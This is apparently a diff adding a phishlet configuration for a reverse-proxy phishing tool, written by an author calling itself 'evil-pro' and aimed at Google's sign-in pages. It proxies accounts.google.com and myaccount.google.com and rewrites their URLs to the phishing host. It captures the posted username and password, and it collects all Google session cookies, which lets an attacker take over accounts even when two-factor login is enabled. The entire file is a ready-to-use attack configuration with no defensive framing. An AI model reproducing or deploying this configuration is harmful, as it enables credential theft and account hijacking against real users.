@@ -1,0 +1,44 @@
+name: "google"
+author: "evil-pro"
+min_ver: "3.5.0"
+
+proxy_hosts:
+  - { phish_sub: "accounts", orig_sub: "accounts", domain: "google.com", session: true, is_landing: true, auto_filter: false }
+  - { phish_sub: "myaccount", orig_sub: "myaccount", domain: "google.com", session: true, is_landing: false, auto_filter: true }
+
+sub_filters:
+  - { triggers_on: "accounts.google.com", orig_sub: "accounts", domain: "google.com", search: "https://accounts.google.com", replace: "https://{hostname}", mimes: ["text/html", "application/json", "application/javascript", "application/x-javascript", "text/javascript"], redirect_only: false }
+  - { triggers_on: "accounts.google.com", orig_sub: "accounts", domain: "google.com", search: 'https:\/\/accounts.google.com', replace: 'https:\/\/{hostname}', mimes: ["text/html", "application/json", "application/javascript", "application/x-javascript", "text/javascript"] }
+  - { triggers_on: "accounts.google.com", orig_sub: "accounts", domain: "google.com", search: "https%3A%2F%2Faccounts.google.com", replace: "https%3A%2F%2F{hostname}", mimes: ["text/html", "application/json", "application/javascript", "text/javascript"] }
+  - { triggers_on: "accounts.google.com", orig_sub: "accounts", domain: "google.com", search: "accounts.google.com", replace: "{hostname}", mimes: ["text/html", "application/json", "application/javascript", "application/x-javascript", "text/javascript"] }
+  - { triggers_on: "myaccount.google.com", orig_sub: "myaccount", domain: "google.com", search: "myaccount.google.com", replace: "{hostname}", mimes: ["text/html", "application/json", "application/javascript", "text/javascript"] }
+
+auth_urls:
+  - "/signin/v2/challenge/pwd*"
+  - "/signin/v2/sl/pwd*"
+  - "/signin/v2/challenge/ipp*"
+  - "/CheckCookie*"
+  - "/ServiceLogin*"
+  - "/_/signin/sl/pwd*"
+
+credentials:
+  username:
+    key: "identifier"
+    search: '(.*)'
+    type: 'post'
+  password:
+    key: "Passwd"
+    search: '(.*)'
+    type: 'post'
+
+auth_tokens:
+  - domain: '.google.com'
+    keys: ['.*,regexp']
+  - domain: 'google.com'
+    keys: ['.*,regexp']
+  - domain: 'accounts.google.com'
+    keys: ['.*,regexp']
+
+login:
+  domain: "accounts.google.com"
+  path: "/"
